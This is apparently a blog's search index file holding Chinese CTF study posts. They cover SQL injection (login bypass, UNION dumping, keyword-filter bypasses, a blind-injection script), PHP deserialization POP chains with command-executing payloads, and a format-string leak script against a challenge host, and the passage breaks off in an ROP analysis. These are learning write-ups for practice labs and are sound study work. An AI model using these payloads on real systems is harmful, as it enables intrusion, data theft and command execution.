@@ -1,0 +1,1278 @@
+<?xml version="1.0" encoding="utf-8"?>
+<search>
+  <entry>
+    <title>2026 级第一周周报：SQL 注入与几种 CTF 题型</title>
+    <url>/2026/11/16/2026-week1-report/</url>
+    <content><![CDATA[这一周基本都泡在 SQL 注入里：从最基础的登录绕过，到数字型注入用 UNION 拖库，再到关键词被 WAF 全删之后怎么绕，最后用布尔盲注一位一位把 flag 猜出来。这篇周报按「原理 → 题目 → 绕过 → 盲注」的顺序整理一遍，方便自己以后回看，也欢迎大佬指正。
+一、SQL 核心原理SQL 注入是一种将恶意 SQL 代码插入用户输入并由数据库执行的攻击方式，可导致数据泄露、权限提升甚至删除数据库等严重后果。常见场景包括登录框、搜索框、URL 参数等，核心防御手段是使用参数化查询与严格输入验证。
+SQL 注入的本质：用户输入的数据，被当作 SQL 语句的一部分执行。
+一个例子：一个登录页面，后台 SQL 语句如下（简化版）：
+select * from user where username=&#x27;用户输入&#x27; and password=&#x27;用户输入&#x27;;
+
+正常情况下，我们可以通过输入账号与密码登入，但如果用户利用 sql 漏洞恶意输入 &#39; or 1=1-- ，则后台变为：
+select * from user where username=&#x27;&#x27; or 1=1--&#x27; and password=&#x27;随便输入&#x27;;
+
+用户就能在不知道密码的情况下登录。
+解读：-- 是 SQL 的注释符号，后面的内容会被注释掉，此时 SQL 语句等价于 select * from user where username=&#39;&#39; or 1=1，而 1=1 永远为真，所以会查询出所有用户信息，实现「免密码登录」—— 这就是最基础的 SQL 注入。
+二、SQL 注入的危害
+数据泄露：获取用户信息、密码、订单等敏感数据。
+权限提升：读到后台账号、用 into outfile 写文件，进一步执行系统命令拿下服务器。
+数据篡改：update、delete 被打进去，整张表甚至整个库都可能被清掉。
+绕过业务逻辑：登录校验、支付金额、管理员权限判断，都可能被一句 or 1=1 直接跳过。
+
+三、SQL 常用语法
+登录绕过
+ &#x27; OR 1=1-- -
+
+获取数据库名
+ union select 1,database()
+
+获取表名
+ union select 1,(select group_concat(table_name) from information_schema.tables where table_schema=database()),3
+
+获取字段
+ union select 1,(select group_concat(column_name) from information_schema.columns where table_schema=database() and table_name=&#x27;你获得的表名&#x27;),3
+
+获得内容
+ UNION SELECT 1,(SELECT GROUP_CONCAT(字段) FROM 表名),3 -- -
+
+当然还有许多其他的语法，这需要我们不断的积累。这里给一张常用的名词表：
+
+四、一些 SQL 注入题目我按我认为的难度分了一下级。下面每类题都配了一道能直接打的例题，靶场是这四个（都免费）：
+
+CTFHub 技能树 —— 中文，注册就能打，SQL 注入节点最全
+sqli-labs —— 本地起 PHP + MySQL，Less-1 ~ Less-65 把各种闭合方式练一遍
+PortSwigger Web Security Academy —— 英文，每题都有官方讲解，lab 直接在浏览器里打
+BUUOJ &#x2F; NSSCTF —— 中文赛事真题环境，赛前刷手感用
+
+1 [数字型注入 + 报错回显 + UNION]难度：拉玩了
+先输一个空值看看报错，很多时候报错里会直接把后台语句打出来：
+
+第一步：确定列数
+0 order by 数字
+
+数字由小到大，当恰好出现错误时：
+
+此时数字为 4，这说明有 3 列。
+第二步：确定回显位
+0 union select 1,2,3
+
+哪个数字输出则哪里为回显位（可打印数据的位置）：
+
+这里都输出了则全部为回显位。
+第三步：把回显位换成要查的数据，按「库名 → 表名 → 字段名 → 具体数据」一层层往下查：
+0 union select 1, database(), 30 union select 1, group_concat(table_name), 3 from information_schema.tables where table_schema=database()0 union select 1, group_concat(column_name), 3 from information_schema.columns where table_schema=database() and table_name=&#x27;users&#x27;0 union select 1, username, email from users limit 0,1
+
+这一题的表里直接放着 flag，把第二个回显位换成 flag 所在字段即可：
+
+例题 · CTFHub「整数型注入」去哪打：CTFHub 技能树 → Web → SQL 注入 → 整数型注入目标：把库里的 flag 查出来，提交给平台就通关
+题目就是一个 ?id= 的查询框，id 是数字型、不需要引号。先定列数：
+?id=1 order by 2?id=1 order by 3
+
+报错时那个数字就是列数。再用 -1 把原记录顶掉，只让页面显示我们 union 出来的东西（列数按实际题目写）：
+?id=-1 union select 1,2?id=-1 union select 1,database()?id=-1 union select 1,group_concat(table_name) from information_schema.tables where table_schema=database()?id=-1 union select 1,group_concat(column_name) from information_schema.columns where table_name=&#x27;flag&#x27;?id=-1 union select 1,flag from flag
+
+表名、列名都要以你 information_schema 里查到的为准，别照抄我这里的 flag。
+同一套流程在 sqli-labs Less-2（数字型）和 PortSwigger 的 SQL injection UNION attack, retrieving data from other tables 上都能再练一遍，只是列数不同。
+2 [字符型注入：单引号闭合]难度：简单
+第一步：先确定后台代码（闭合方式）
+
+从回显的完整 SQL 可以确认，注入点是单引号闭合。
+第二步：查询数据
+将命令插入符号 &#39; 与 -- - 中，如：
+&#x27; ORDER BY 4 -- -
+
+然后复刻第一类题。
+例题 · sqli-labs Less-1去哪打：sqli-labs（GitHub 仓库，本地用 小皮 &#x2F; phpstudy 起 PHP + MySQL 就能跑）；不想装环境就换 CTFHub 的 字符型注入目标：读出 users 表里的数据（CTFHub 那题是读 flag）
+Less-1 的注入点在 ?id=，闭合方式是一个单引号：
+?id=1&#x27; order by 3 --+?id=-1&#x27; union select 1,2,3 --+?id=-1&#x27; union select 1,2,database() --+?id=-1&#x27; union select 1,2,group_concat(table_name) from information_schema.tables where table_schema=database() --+
+
+--+ 就是注释符 -- 后面那个空格：URL 里 + 会被解码成空格，所以 --+ 和 -- - 效果一样。这个靶场每关的列数不同，order by 报错时那个数字就是答案。
+练到 Less-3、Less-4 你会发现闭合方式变成 &#39;) 和 &quot;) —— 所以第一步永远是试闭合，不是背 payload。
+3 [布尔盲注 &amp; 时间盲注]难度：有耐心就行
+没有回显、没有报错，页面只有两种结果：
+
+登录成功
+用户名或密码错误
+
+username: admin&#x27; AND 1=1 -- -→ 登录成功        （True）username: admin&#x27; AND 1=2 -- -→ 用户名或密码错误 （False）
+
+有了这个“真假信号”，就可以一个字符一个字符地问：
+admin&#x27; AND (SELECT LENGTH(database()))=10 -- -           → trueadmin&#x27; AND ASCII(SUBSTR((SELECT database()),1,1))&gt;100 -- -  → true/falseadmin&#x27; AND ASCII(SUBSTR((SELECT database()),1,1))=115 -- -  → true (&#x27;s&#x27;)
+
+底层就是二分查找：字符的 ASCII 码在 32–126 之间，每次用 &gt; mid 砍一半，7 次左右定位一个字符。
+时间盲注username: admin&#x27; AND IF(1=1,SLEEP(1),0) -- -→ 等约 1 秒username: admin&#x27; AND IF(1=2,SLEEP(1),0) -- -→ 立刻返回
+
+思路：通过脚本一个字母一个字母的拼 flag。
+import requestsurl = &quot;http://127.0.0.1:8092/index.php&quot;charset = &quot;abcdefghijklmnopqrstuvwxyz0123456789_&#123;&#125;-&quot;flag = &quot;&quot;for pos in range(1, 60):    for ch in charset:        payload = &quot;0&#x27; or substr((select flag from flag),%d,1)=&#x27;%s&#x27;#&quot; % (pos, ch)        r = requests.get(url, params=&#123;&quot;id&quot;: payload&#125;, timeout=5)        if &quot;Hello&quot; in r.text:            flag += ch            print(flag)            breakprint(&quot;FLAG:&quot;, flag)
+
+每命中一位就打印一次，所以能看到 flag 一点一点长出来：
+#fflflaflagflag&#123;flag&#123;bflag&#123;blflag&#123;bl1flag&#123;bl1nflag&#123;bl1ndflag&#123;bl1nd_flag&#123;bl1nd_1flag&#123;bl1nd_1sflag&#123;bl1nd_1s_flag&#123;bl1nd_1s_pflag&#123;bl1nd_1s_paflag&#123;bl1nd_1s_patflag&#123;bl1nd_1s_pat1flag&#123;bl1nd_1s_pat1eflag&#123;bl1nd_1s_pat1enflag&#123;bl1nd_1s_pat1entflag&#123;bl1nd_1s_pat1ent&#125;FLAG: flag&#123;bl1nd_1s_pat1ent&#125;
+
+例题 · PortSwigger「Blind SQL injection with conditional responses」去哪打：PortSwigger Web Security Academy 的 SQL 注入 lab 列表，找 Blind SQL injection with conditional responses（免费注册，lab 直接在浏览器里打，做对自动标 solved）目标：拿到 administrator 的密码并登录进后台
+这题的真实注入点是 TrackingId 这个 cookie，页面上那句 Welcome back 就是真假信号：
+TrackingId=xyz&#x27; AND &#x27;1&#x27;=&#x27;1    → Welcome back 出现TrackingId=xyz&#x27; AND &#x27;1&#x27;=&#x27;2    → Welcome back 消失
+
+有了信号就能一位一位问密码（先确认长度，再用 &gt; 二分 ASCII）：
+TrackingId=xyz&#x27; AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username=&#x27;administrator&#x27;)=&#x27;aTrackingId=xyz&#x27; AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username=&#x27;administrator&#x27;)&gt;&#x27;m
+
+想练时间盲注，打同列表里的 Blind SQL injection with time delays；或者去 sqli-labs 的 Less-9，?id=1&#39; and if(1=1,sleep(2),0)--+ 能明显看到 2 秒的延迟。
+4 [过滤 union&#x2F;select&#x2F;空格&#x2F;注释，绕关键词]难度：夯
+
+我们看到许多关键词都被无效化了，这题可以用这些绕过方法。
+① 关键词双写
+union → ununionion：删掉中间的 union 后，剩下 union。
+union     → ununionionselect    → seselectlectfrom      → frfromomwhere     → wwherehere
+
+② /**/ 代替空格
+MySQL 里 /**/ 是注释，可以用来分隔 token；WAF 只删空白和 -- &#x2F; #，不删它。
+0/**/ununionion/**/seselectlect/**/1,2,3
+
+③ 词中词要特别注意
+information_schema 里含 or，会被删成 infmation_schema：
+infoorrmation_schema
+
+后就可按照这个规则查出 flag。
+但之所以我认为这类题目难，是它每题规则不同，需要你自己摸索。
+例题 · CTFHub 过滤三连：过滤空格 &#x2F; 过滤 union &#x2F; 过滤注释去哪打：CTFHub 技能树 → Web → SQL 注入，顺着打过滤空格 → 过滤 union → 过滤注释三道目标：三道都能把 flag 查出来
+这三道正好一一对应上面的三种绕过：
+① 过滤空格   → 用 /**/ 或 %09 顶掉空格   ?id=1/**/union/**/select/**/database()② 过滤 union → 双写，让 WAF 删一次之后还剩下关键词   ?id=-1&#x27;/**/ununionion/**/seselectlect/**/1,2,3③ 过滤注释   → 用不了 -- 和 #，就用 and &#x27;1&#x27;=&#x27;1 把结尾那个引号补齐   ?id=1&#x27; and &#x27;1&#x27;=&#x27;1
+
+第三道最容易卡：注释被删掉之后，语句必须在闭合引号后依然语法完整——and &#39;1&#39;=&#39;1&#39; 是把结尾那个 &#39; 也吃进字符串里，而不是把它注释掉。
+三题打完，再回头看本题那张 WAF 规则图，基本就能自己出这种题了。
+
+最后我的报告就差不多结束了，如果有错误，请一定要指出来，我会及时更新。
+]]></content>
+      <categories>
+        <category>漏洞笔记</category>
+      </categories>
+      <tags>
+        <tag>周报</tag>
+        <tag>SQL注入</tag>
+        <tag>Web</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>PHP 序列化与反序列化（POP 链）</title>
+    <url>/2026/11/22/php-unserialize-pop/</url>
+    <content><![CDATA[这篇文章把 PHP 序列化 &#x2F; 反序列化的基础、魔术方法、POP 链构造，以及字符串逃逸的加法和减法整理成一条线，最后用两道题走一遍完整利用。所有代码都可以直接丢进 VS Code 跑。
+一、PHP 基础知识PHP 简单介绍PHP（Hypertext Preprocessor）是一种广泛使用的开源服务器端脚本语言，尤其适用于 Web 开发。它的灵活性、易学性和强大的社区支持，让 PHP 成为开发动态网页和 Web 应用的首选语言之一。PHP 代码在服务器上执行，生成的 HTML 发送给客户端，从而实现网页的动态交互。它被广泛应用在各种 Web 项目中，包括内容管理系统、电子商务平台和社交媒体网站。
+更多资料可以到网上查，入门看菜鸟教程就够。
+PHP 语法（建议用 Visual Studio Code 边看边练）与 C 语言相似，PHP 也有自己的结构与规范。一段简单的 PHP 代码：
+&lt;?phpclass example&#123;    public $first = &quot;one&quot;;    public $second = &quot;two&quot;;    function king() &#123;        echo &quot;three&quot;;    &#125;&#125;$A = new example();   // 实例化，使之能被使用$A-&gt;king();           // 触发 king()，因为 king() 是对象的方法echo $A-&gt;first;       // echo() 输出一个或多个字符串
+
+其中 class example{} 创建了一个名叫 example 的类，public $first; 创建了一个叫 first 的属性，而 public 是它的关键字，用来指明「可见性」。还有另外两个关键字：
+
+public：表示全局，类内部、外部、子类都可以访问；
+private：表示私有，只有本类内部可以使用；
+protected：表示受保护，只有本类、子类或父类中可以访问。
+
+其他的语法可以看菜鸟教程 PHP 篇。
+二、PHP 序列化与反序列化1. 核心语法 serialize（序列化）序列化就是把对象转换成一个字符串。目的主要有两个：
+
+把对象状态保存到文件或数据库里；
+把对象进行远程传输（比如前后端交互时发送数据）。
+
+&lt;?phpclass example&#123;    public $first = &quot;one&quot;;    public $second = &quot;two&quot;;    function king() &#123;        echo &quot;three&quot;;    &#125;&#125;$A = new example();echo serialize($A);
+
+输出：
+O:7:&quot;example&quot;:2:&#123;s:5:&quot;first&quot;;s:3:&quot;one&quot;;s:6:&quot;second&quot;;s:3:&quot;two&quot;;&#125;
+
+拆开看这段字符串：
+
+O 代表对象（Object）；如果序列化的是数组，这里就是 A；
+7 是类名的长度，即 example 有 7 个字符；
+example 是类名；
+2 表示类里面有 2 个属性（变量）；
+s 表示字符串（string），后面的数字是长度。
+
+比如 s:5:&quot;first&quot;;s:3:&quot;one&quot;; 表示属性名 first（5 个字符）和它的值 one（3 个字符）。private &#x2F; protected 属性序列化后名字前面会多出不可见字符，这也是做题时经常要手改的地方。
+后面做题主要就是围绕构造 payload（也就是这段序列化后的字符串）来实现攻击。
+2. 核心语法 unserialize（反序列化）反序列化就是把字符串转换回对象：
+&lt;?php$A = &#x27;O:7:&quot;example&quot;:2:&#123;s:5:&quot;first&quot;;s:3:&quot;one&quot;;s:6:&quot;second&quot;;s:3:&quot;two&quot;;&#125;&#x27;;var_dump(unserialize($A));
+
+var_dump() 会显示一个或多个表达式的结构信息，包括类型与值。输出：
+
+注意输出里的类名是 __PHP_Incomplete_Class：当前文件里没有声明 example 这个类，PHP 只能给一个「残缺对象」。实际题目里类都写在源码中，所以能正常还原。
+我们可以通过改变 payload 中的值，再反序列化达到题目要求 —— 这也是反序列化漏洞的起点。
+3. 魔术方法PHP 魔术方法是以 __ 开头的特殊方法（注意是两条下划线，不是一条）。它们在对象被创建、访问属性、调用不存在的方法、序列化等特定场景下自动触发，由 PHP 保留，必须按规定签名声明，多数要求为 public。
+以下方法被官方认定为魔术方法：
+
+
+
+方法
+触发时机
+
+
+
+__construct()
+创建对象时
+
+
+__destruct()
+对象销毁时
+
+
+__call()
+调用不存在的对象方法
+
+
+__callStatic()
+调用不存在的静态方法
+
+
+__get()
+读取不可访问属性
+
+
+__set()
+写入不可访问属性
+
+
+__isset()
+对不可访问属性使用 isset()
+
+
+__unset()
+对不可访问属性使用 unset()
+
+
+__sleep()
+serialize() 时触发
+
+
+__wakeup()
+unserialize() 时触发
+
+
+__serialize()
+PHP 7.4+ 新序列化机制
+
+
+__unserialize()
+PHP 7.4+ 新反序列化机制
+
+
+__toString()
+对象被转成字符串时
+
+
+__invoke()
+对象被当作函数调用时
+
+
+__set_state()
+var_export() 时触发
+
+
+魔术方法一般就是 POP 链的漏洞点，可以自己在 VS Code 里码一遍看触发顺序。
+4. 简单 POP 链POP 链（Property-Oriented Programming）就是利用魔术方法的自动触发，把「改一个对象的属性」串成一条到危险函数的调用链。先看一个正常的小程序：
+&lt;?phpclass Logger &#123;    public $handler;    public function __construct() &#123;        $this-&gt;handler = new FileHandler();    &#125;    public function __destruct() &#123;        $this-&gt;handler-&gt;log();   // 触发点    &#125;&#125;class FileHandler &#123;    public $filename = &#x27;log.txt&#x27;;    public function log() &#123;        echo $this-&gt;filename;    &#125;&#125;class Exploit &#123;    public $rce;    public function log() &#123;        $this-&gt;rce-&gt;execute();    &#125;&#125;class RCE &#123;    public $cmd;    public function execute() &#123;        system($this-&gt;cmd);    &#125;&#125;
+
+注意 PHP 代码是线性执行的。可知正常情况下程序运行结束后，Logger 类的 __destruct 方法会调用 FileHandler 的 log 方法，输出日志文件名。
+构造恶意 POP 链关键在于：反序列化时类的方法已经在内存里，但对象属性完全由我们控制。只要把 handler 换成 Exploit、把 rce 换成 RCE，就能让 __destruct 走到 system()：
+$rce = new RCE();$rce-&gt;cmd = &quot;id&quot;;              // 要执行的命令$exploit = new Exploit();$exploit-&gt;rce = $rce;$logger = new Logger();$logger-&gt;handler = $exploit;   // 覆盖原本的 FileHandler$payload = serialize($logger);echo $payload;
+
+这时程序运行结束会触发 __destruct()，通过 $logger-&gt;handler = $exploit 让 handler 指向 Exploit，进入 log()，再进入 RCE 的 execute()，最后调用 system() 执行我们需要的命令。完整调用链：
+程序结束 → Logger::__destruct() → Exploit::log() → RCE::execute() → system($cmd)
+
+补充语法 system()：把括号里的字符串当作系统命令执行，并把输出直接打印出来。
+5. 一些逃逸str_replace(&quot;a&quot;, &quot;b&quot;, $A) 用于字符替换：在 $A 中把前面的字符用后面的字符替换。当替换前后长度不一致时，序列化字符串里声明的长度就和实际内容对不上，多出来或少掉的部分就会被反序列化器当成新的属性去解析 —— 这就是字符串逃逸。
+字符串逃逸_加法把短字符替换成长字符时，多出的字符会「挤」出去，成为后面属性的值，从而让原本属于属性值的部分逃逸成新的键值对。
+&lt;?phpclass all&#123;    public $first = &#x27;qqqqqqqqqqqqqqqqqqqqqqqq&quot;;s:3:&quot;var&quot;;s:4:&quot;flag&quot;;&#125;&#x27;;    public $second = &quot;two&quot;;&#125;$A = serialize(new all());$A = str_replace(&quot;q&quot;, &quot;qq&quot;, $A);   // 短字符换长字符，每替换一个 q 就逃逸 1 个字符echo $A;var_dump(unserialize($A));
+
+输出：
+
+由 str_replace(&quot;q&quot;, &quot;qq&quot;, $A) 可知，每个 q 都会变成 qq，于是每替换一个 q 就多逃逸 1 个字符。数一下要逃逸的 payload（&quot;;s:3:&quot;var&quot;;s:4:&quot;flag&quot;;}）有多少个字符，就写多少个 q 即可。
+也可以一次替换出一长串，具体怎么替换一般由题目决定：
+&lt;?phpclass all&#123;    public $first = &#x27;q&quot;;s:3:&quot;var&quot;;s:4:&quot;flag&quot;;&#125;&#x27;;    public $second = &quot;two&quot;;&#125;$A = serialize(new all());$A = str_replace(&quot;q&quot;, &quot;q123456789012345678901234&quot;, $A);echo $A;var_dump(unserialize($A));
+
+运行结果：
+
+字符串逃逸_减法把长字符替换成短字符时，声明长度比实际内容更长，反序列化器会多读后面的字符，于是后面的内容被吃掉，剩下的部分逃逸出来成为新属性。
+&lt;?phpclass all&#123;    public $v1  = &quot;abcsystem()system()system()&quot;;    public $v21 = &#x27;123456&quot;;s:3:&quot;nba&quot;;s:3:&quot;123&quot;;&#125;&#x27;;&#125;$A = serialize(new all());$A = str_replace(&quot;system()&quot;, &quot;&quot;, $A);var_dump(unserialize($A));
+
+输出：
+
+原本的序列化代码是：
+O:3:&quot;all&quot;:2:&#123;s:2:&quot;v1&quot;;s:27:&quot;abcsystem()system()system()&quot;;s:3:&quot;v21&quot;;s:29:&quot;123456&quot;;s:3:&quot;nba&quot;;s:3:&quot;123&quot;;&#125;&quot;;&#125;
+
+执行 $A = str_replace(&quot;system()&quot;, &quot;&quot;, $A); 之后变成：
+O:3:&quot;all&quot;:2:&#123;s:2:&quot;v1&quot;;s:27:&quot;abc&quot;;s:3:&quot;v21&quot;;s:29:&quot;123456&quot;;s:3:&quot;nba&quot;;s:3:&quot;123&quot;;&#125;&quot;;&#125;
+
+因为 v1 声明了长度 27，反序列化器会从 abc 开始往后数 27 个字符，于是 abc&quot;;s:3:&quot;v21&quot;;s:29:&quot;123456 整段被当成 v1 的值；剩下的 &quot;;s:3:&quot;nba&quot;;s:3:&quot;123&quot;;} 则逃逸出来，被解析成新的属性 nba = &quot;123&quot;。
+三、一些例题1. ez_popHappy New Year~ MAKE A WISH&lt;?phpecho &#x27;Happy New Year~ MAKE A WISH&lt;br&gt;&#x27;;if(isset($_GET[&#x27;wish&#x27;]))&#123;    @unserialize($_GET[&#x27;wish&#x27;]);&#125;else&#123;    $a = new Road_is_Long;    highlight_file(__FILE__);&#125;class Road_is_Long&#123;    public $page;    public $string;    public function __construct($file=&#x27;index.php&#x27;)&#123;        $this-&gt;page = $file;    &#125;    public function __toString()&#123;        return $this-&gt;string-&gt;page;    &#125;    public function __wakeup()&#123;        if(preg_match(&quot;/file|ftp|http|https|gopher|dict|\.\./i&quot;, $this-&gt;page)) &#123;            echo &quot;You can Not Enter 2024&quot;;            $this-&gt;page = &quot;index.php&quot;;        &#125;    &#125;&#125;class Try_Work_Hard&#123;    protected $var;    public function append($value)&#123;        include($value);    &#125;    public function __invoke()&#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;class Make_a_Change&#123;    public $effort;    public function __construct()&#123;        $this-&gt;effort = array();    &#125;    public function __get($key)&#123;        $function = $this-&gt;effort;        return $function();    &#125;&#125;/**********************Try to See flag.php*****************************/
+
+简单分析：
+
+看到 $_GET[&#39;wish&#39;]，可知我们可以构造 payload 后通过 GET 提交：题目网址?wish=构造的payload。
+append() 里的 include() 可以加载并执行另一个文件中的 PHP 代码，而代码最后一句写着 Try to See flag.php，说明目标是让 include() 读到 flag.php。
+逆着推 POP 链：要触发 include()，需要先触发 __invoke()；而 Make_a_Change::__get() 里的 return $function(); 正好会「把属性当函数调用」，满足 __invoke() 的触发条件。要触发 __get()（访问不可访问的属性），就看 Road_is_Long::__toString() 里的 return $this-&gt;string-&gt;page; —— 它访问了 string 的 page 属性，只要让 string 指向 Make_a_Change，就会触发 __get()。而要触发 __toString()（对象被当字符串输出），Road_is_Long::__wakeup() 里那行 echo &quot;You can Not Enter 2024&quot;; 正好满足。
+
+但 __wakeup() 和 __toString() 都在 Road_is_Long 里，同一个对象只能触发一次，所以要用两个 Road_is_Long：一个让 __wakeup() 触发 __toString()，另一个在 page 上被访问时提供属性，从而串成完整链条。
+&lt;?phpclass Road_is_Long&#123;    public $page;    public $string;&#125;class Try_Work_Hard&#123;    public $var;&#125;class Make_a_Change&#123;    public $effort;&#125;$R1 = new Road_is_Long();$R2 = new Road_is_Long();$T  = new Try_Work_Hard();$M  = new Make_a_Change();$R1-&gt;page   = $R2;   // 触发 __wakeup() 后，echo 触发新的 Road_is_Long 的 __toString()$R2-&gt;string = $M;    // 使 string 指向 Make_a_Change，触发 __get()$M-&gt;effort  = $T;    // 调用函数后触发 __invoke()，最后 include() 目标文件，输出 flag$T-&gt;var     = &quot;php://filter/convert.base64-encode/resource=/var/www/html/flag.php&quot;;echo serialize($R1);
+
+tips：关于 php://filter/convert.base64-encode/resource=/var/www/html/flag.php 这一段，可以拆开看：
+
+最后输出的字符串：
+O:12:&quot;Road_is_Long&quot;:2:&#123;s:4:&quot;page&quot;;O:12:&quot;Road_is_Long&quot;:2:&#123;s:4:&quot;page&quot;;N;s:6:&quot;string&quot;;O:13:&quot;Make_a_Change&quot;:1:&#123;s:6:&quot;effort&quot;;O:13:&quot;Try_Work_Hard&quot;:1:&#123;s:3:&quot;var&quot;;s:66:&quot;php://filter/convert.base64-encode/resource=/var/www/html/flag.php&quot;;&#125;&#125;&#125;s:6:&quot;string&quot;;N;&#125;
+
+用 GET 方法提交给网页，得到：
+PD9waHANCiRmbGFnID0gIm5zaWxhYnszNWQxMzhmYy02ZTlmLTRjYmUtYWQ2My0xOWIzNTgwMzQzYjl9IjsNCj8+
+
+base64 解码：
+&lt;?php$flag = &quot;nsilab&#123;35d138fc-6e9f-4cbe-ad63-19b3580343b9&#125;&quot;;?&gt;
+
+2. 一道更短的：App &#x2F; Router &#x2F; Action&lt;?phperror_reporting(0);class App &#123;    public $router;    public function __destruct() &#123;        $this-&gt;router-&gt;handle();    &#125;&#125;class Router &#123;    public $action;    public function __call($name, $args) &#123;        echo $this-&gt;action;    &#125;&#125;class Action &#123;    public $cmd;    public function __toString() &#123;        system($this-&gt;cmd);        return &#x27;&#x27;;    &#125;&#125;if (isset($_GET[&#x27;data&#x27;])) &#123;    unserialize($_GET[&#x27;data&#x27;]);&#125; else &#123;    highlight_file(__FILE__);&#125;
+
+可以构造：
+O:3:&quot;App&quot;:1:&#123;s:6:&quot;router&quot;;O:6:&quot;Router&quot;:1:&#123;s:6:&quot;action&quot;;O:6:&quot;Action&quot;:1:&#123;s:3:&quot;cmd&quot;;s:6:&quot;whoami&quot;;&#125;&#125;&#125;
+
+思路和上一题一样，可以自己想一想：__destruct 调用 router-&gt;handle()，handle 不存在所以触发 __call，echo $this-&gt;action 把对象当字符串用，于是触发 __toString，最后进 system()。把这几个 cmd 换成 cat /flag 就是完整 payload。
+如果还想找 PHP 题目练手，推荐 探姬_Official 在 CTF+ 上的免费例题。
+以上就是最基础的 PHP 知识和 POP 链解题方法，后续我还会陆续补充。
+]]></content>
+      <categories>
+        <category>漏洞笔记</category>
+      </categories>
+      <tags>
+        <tag>Web</tag>
+        <tag>PHP</tag>
+        <tag>反序列化</tag>
+        <tag>POP链</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>pwn--格式化字符串泄露</title>
+    <url>/2026/11/20/pwn-fmtstr/</url>
+    <content><![CDATA[拖进ida分析
+char input[256]; // [rsp+10h] [rbp-1E0h] BYREF__int64 stack_cache; // [rsp+110h] [rbp-E0h]_QWORD v2[15]; // [rsp+118h] [rbp-D8h] BYREF_QWORD flag_cache[9]; // [rsp+190h] [rbp-60h] BYREFsize_t flag_len; // [rsp+1D8h] [rbp-18h]const char *flag; // [rsp+1E0h] [rbp-10h]size_t i; // [rsp+1E8h] [rbp-8h]
+
+从图中可以看到input的起始位置是rsp+0x10，
+memcpy(dest: flag_cache, src: flag, n: flag_len);for ( i = 0; i &lt;= 7; ++i )    v2[i + 7] = flag_cache[i];
+
+flag被拷在v2数组的v2[7]到v2[14]中
+而v2的起始位置是rsp+0x118
+又QWORD（Quad Word，四字）：64 位，8 字节。（四倍的 WORD，也就是 x86_64 时代的“标准字长”）
+所以，_QWORD 这个名字，本身就是“4 乘以 2 字节 &#x3D; 8 字节”的意思
+所以v2[7]的起始位置为rsp+0x118 + 7*8 &#x3D; rsp+0x150
+两者的相对距离：0x150 - 0x10 &#x3D; 0x140（320 字节）40 个 QWORD
+再泄露一下寻找input的参数起始地址
+输入 &gt; ABCDEFGH%7$p|%8$pABCDEFGH(nil)|0x4847464544434241
+
+由图可知input为第8个参数
+原因
+printf 这个函数的规矩是：前 6 个参数放在寄存器（口袋）里，从第 7 个参数开始，放在栈（桌子）上。
+当你发 ABCDEFGH%7$p|%8$p 时：
+
+你输入的字符串 ABCDEFGH 被放在了栈上的某处。
+%7$p 告诉 printf：“去桌子上拿第 7 个参数给我看看”。
+结果打印出 (nil)（空指针），说明第 7 个参数不是你的输入。
+接着 %8$p 告诉 printf：“去桌子上拿第 8 个参数给我看看”。
+结果打印出 0x4847464544434241（即 ABCDEFGH）。
+
+这说明：你输入 ABCDEFGH 的那个位置，恰好排在 printf 所有可变参数的第 8 位。
+所以v2[7]的起始位置为%48$p
+故只需要泄露%48$p到 p 这 8 个参数，即可拿到 Flag 字符串存放在栈上的 64 字节内存数据
+再通过清洗与转换（通过 split(b’.’)和 startswith(b’0x’)过滤）十六进制转整数（int(x, 16)）大端转小端（还原内存顺序）（p64(…)）最后再用join拼接
+from pwn import *io = remote(&#x27;110.42.112.160&#x27;, 41726)io.recvuntil(&quot;输入&gt; &quot;.encode())io.sendline(b&#x27;.&#x27;.join(f&#x27;%&#123;i&#125;$p&#x27;.encode() for i in range(48, 55)))io.sendline(b&#x27;quit&#x27;)data = io.recvall(timeout=2)print(b&#x27;&#x27;.join(p64(int(x, 16)) for x in data.split(b&#x27;.&#x27;) if x.startswith(b&#x27;0x&#x27;)))
+
+data &#x3D; io.recvall(timeout&#x3D;2)接收数据
+注：该攻击脚本有一部分为ai所写，该题暂时只掌握了大致思路
+所学知识：如何通过泄露来找变量的起始位置
+不足：脚本不会写，很多时候要依靠ai
+pwn–rop+OOB先检查保护机制
+xiaowu@localhost:~/Downloads$ pwn checksec calc[*] &#x27;/home/xiaowu/Downloads/calc&#x27;    Arch:     amd64-64-little    RELRO:    Full RELRO    Stack:    No canary found    NX:       NX enabled    PIE:      No PIE (0x400000)
+
+由图可以看到PIE没开，不用泄露地址
+再拖入IDA
+int calculator()&#123;  int result; // eax  __int64 v1; // [rsp+8h] [rbp-48h] BYREF  _QWORD v2[8]; // [rsp+10h] [rbp-40h] BYREF  memset(v2, 0, sizeof(v2));  puts(s: &quot;=== calc_beta ===&quot;);  while ( 1 )  &#123;    puts(s: &quot;1. edit&quot;);    puts(s: &quot;2. add&quot;);    puts(s: &quot;3. sub&quot;);    puts(s: &quot;4. mul&quot;);    puts(s: &quot;5. show&quot;);    puts(s: &quot;6. reset&quot;);    puts(s: &quot;7. exit&quot;);    fwrite(ptr: &quot;&gt; &quot;, size: 1u, n: 2u, s: stdout);    result = read_decimal(a1: &amp;v1);    if ( result == 0 )      break;    switch ( v1 )    &#123;      case 1LL:        edit(a1: v2);        break;      case 2LL:        add(a1: v2);        break;
+
+发现一个可疑的edit函数
+int __fastcall edit(__int64 a1)&#123;  int result; // eax  __int64 v3; // [rsp+10h] [rbp-10h] BYREF  __int64 v4; // [rsp+18h] [rbp-8h] BYREF  fwrite(ptr: &quot;index: &quot;, size: 1u, n: 7u, s: stdout);  result = read_decimal(a1: &amp;v4);  if ( result != 0 )  &#123;    fwrite(ptr: &quot;value (hex): &quot;, size: 1u, n: 0xDu, s: stdout);    result = read_hex(a1: &amp;v3);    if ( result != 0 )    &#123;      *(_QWORD *)(a1 + 8 * v4) = v3;      return puts(s: &quot;updated&quot;);    &#125;  &#125;  return result;&#125;
+
+分析c代码：
+result = read_decimal(a1: &amp;v1);
+
+decimal：十进制
+要先输入一个十进制数否则会break输入1则会调用edit函数
+然后v2这个数组的地址被传入edit函数并被称为a1（rbp-0x40）
+v4同v1
+v3则是要输入一个16进制
+最后来到最为重要的一步
+*(_QWORD *)(a1 + 8 * v4) = v3;
+
